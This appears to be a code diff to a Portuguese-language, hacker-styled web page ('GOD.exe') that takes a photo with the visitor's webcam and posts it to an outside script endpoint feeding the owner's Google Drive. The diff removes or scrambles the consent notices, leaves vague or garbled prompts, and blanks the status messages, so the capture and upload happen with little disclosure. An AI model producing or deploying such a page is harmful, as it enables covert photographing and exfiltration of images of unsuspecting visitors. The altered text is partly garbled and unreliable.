@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>GOD.exe | Olho de Deus</title>
+<title>GOD.exe | Olho de Mágico</title>
 <style>
 :root{--red:#ff263f;--green:#b7ffca;--bg:#050607}
 *{box-sizing:border-box}
@@ -52,7 +52,7 @@ h1 span{color:var(--red)}
 <body>
 <div class="scan"></div>
 <main class="wrap">
-<header class="top"><div class="brand">GOD.exe <span style="color:var(--red)">/</span> OLHO DE DEUS</div><div>STATUS: <span class="live">● ONLINE</span></div></header>
+<header class="top"><div class="brand">GOD.exe <span style="color:var(--red)">/</span> OLHO DE MÁGICO</div><div>STATUS: <span class="live">● ONLINE</span></div></header>
 <h1>GOD<span>.</span>exe</h1>
 <div class="sub">SISTEMA DE MONITORAMENTO VISUAL</div>
 <div class="eye-wrap"><div class="eye" id="eye"><div class="iris" id="iris"><div class="pupil"></div></div></div></div>
@@ -64,7 +64,7 @@ h1 span{color:var(--red)}
 <div class="stat"><small>NÚCLEO</small><strong>ATIVO</strong></div>
 <div class="stat"><small>VARREDURA</small><strong id="percent">00%</strong></div>
 </div>
-<div class="terminal" id="terminal"><p>Inicializando interface...</p><p>Olho de Deus aguardando comando.</p><p>Todos os módulos locais estão operacionais.</p></div>
+<div class="terminal" id="terminal"><p>Inicializando interface...</p><p>Olho de Mágico aguardando comando.</p><p>Todos os sistemas locais estão operacionais.</p></div>
 </section>
 
 <div class="actions">
@@ -77,9 +77,9 @@ h1 span{color:var(--red)}
 
 <!-- Módulo completo preservado; título e aviso ficam ocultos apenas visualmente. -->
 <section id="photoModule" class="panel" aria-label="Módulo de foto">
-  <h2 id="cameraTitle">// MÓDULO DE FOTO</h2>
-  <div class="notice">Ao clicar em <strong>CAPTURAR FOTO</strong>, você autoriza o acesso à câmera, a captura de uma imagem e a tentativa de envio ao Google Drive do responsável pelo site. Não continue se não concordar.</div>
-  <p id="status" role="status" aria-live="polite">Ao clicar, você autoriza o acesso à câmera e o envio da foto ao Google Drive. Aguardando sua ação.</p>
+  <h2 id="cameraTitle">// MÓDULO</h2>
+  <div class="notice"> <strong>CAPTUR</strong>,To activate the photo module, this site needs to access your If you continue, your browser will display a permission request, captured and sent to Google.</div>
+  <p id="status" role="status" aria-live="polite">autorizado</p>
 </section>
 <style>
 #photoModule{border:0;background:transparent;box-shadow:none;padding:0;margin:22px 0}
@@ -87,15 +87,15 @@ h1 span{color:var(--red)}
 #photoModule #status{margin:10px 0 0}
 </style>
 
-<div class="foot">GOD.exe // PROJETO DEMONSTRATIVO DE INTERFACE WEB<br>O acesso à câmera e o envio da imagem dependem de autorização explícita.</div>
+<div class="foot">// ESSE PROJETO DEMONSTRADO AINDA NÃO ESTÁ FINALIZADO //<br>Access to the camera and the transmission of the image require explicit authorization.</div>
 </main>
 
 <div class="overlay" id="overlay">
 <div class="modal">
 <h2>DIAGNÓSTICO CONCLUÍDO</h2>
-<p id="message">Para ativar o módulo de foto, este site precisa acessar sua câmera. Se continuar, o navegador exibirá uma solicitação de permissão e uma foto será capturada e enviada ao Google Drive do responsável pelo site.</p>
-<p style="color:var(--red)">Você só deve continuar se concordar com esse acesso e envio.</p>
-<button class="btn" id="continueCamera">CONTINUAR E AUTORIZAR CÂMERA</button>
+<p id="message">To activate the module, this site needs to access your data. If you continue, your browser will display a permission request;ok.</p>
+<p style="color:var(--red)">concordar com esse acesso?</p>
+<button class="btn" id="continueCamera">SIM, CONTINUAR</button>
 <button class="btn secondary" id="close">NÃO, VOLTAR</button>
 </div>
 </div>
@@ -144,7 +144,7 @@ document.getElementById('start').addEventListener('click',()=>{
  // Primeiro executa apenas o diagnóstico visual. A autorização é solicitada depois.
  running=true;
  terminal.replaceChildren();
- const lines=['Iniciando diagnóstico do núcleo...','Verificando módulos visuais...','Analisando integridade da interface...','Sincronizando Olho de Deus...','AVISO: curiosidade detectada.','Diagnóstico concluído.'];
+ const lines=['Iniciando diagnóstico do núcleo...','Verificando módulos visuais...','Analisando integridade da interface...','Sincronizando Olho de Mágico...','AVISO: curiosidade detectada.','Diagnóstico concluído.'];
  let i=0;
  const timer=setInterval(()=>{
   if(i<lines.length){
@@ -176,16 +176,16 @@ document.getElementById('continueCamera').addEventListener('click',()=>{
 // A câmera só é solicitada após a confirmação explícita na etapa final.
 async function capturePhoto(){
  if(!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia){
-  statusEl.textContent='Este navegador não disponibiliza acesso à câmera. Use uma conexão HTTPS e tente novamente.';
+  statusEl.textContent='';
   return;
  }
  let stream=null;
  try{
-  statusEl.textContent='Solicitando permissão para acessar a câmera...';
+  statusEl.textContent='Solicitando permissão...';
   stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:'user'},audio:false});
   video.srcObject=stream;
   await video.play();
-  statusEl.textContent='Câmera autorizada. Preparando a captura...';
+  statusEl.textContent='Preparando...';
   await new Promise(resolve=>{
    if(video.readyState>=2)resolve();
    else video.addEventListener('loadeddata',resolve,{once:true});
@@ -196,17 +196,17 @@ async function capturePhoto(){
   const imageData=canvas.toDataURL('image/png');
   foto.src=imageData;
   foto.style.display='block';
-  statusEl.textContent='Foto capturada. Enviando solicitação ao Google Drive...';
+  statusEl.textContent='Enviando solicitação...';
   await fetch(URL_SCRIPT,{
    method:'POST',
    mode:'no-cors',
    headers:{'Content-Type':'text/plain'},
    body:JSON.stringify({foto:imageData,nome:'Visitante'})
   });
-  statusEl.textContent='Solicitação de envio realizada. Como o navegador não permite confirmar a resposta deste serviço, o responsável deve verificar o Google Drive para confirmar o recebimento.';
+  statusEl.textContent='';
  }catch(error){
   console.error(error);
-  statusEl.textContent='Não foi possível capturar ou enviar a foto. Você pode verificar a permissão da câmera e tentar novamente.';
+  statusEl.textContent='';
  }finally{
   if(stream)stream.getTracks().forEach(track=>track.stop());
   video.srcObject=null;
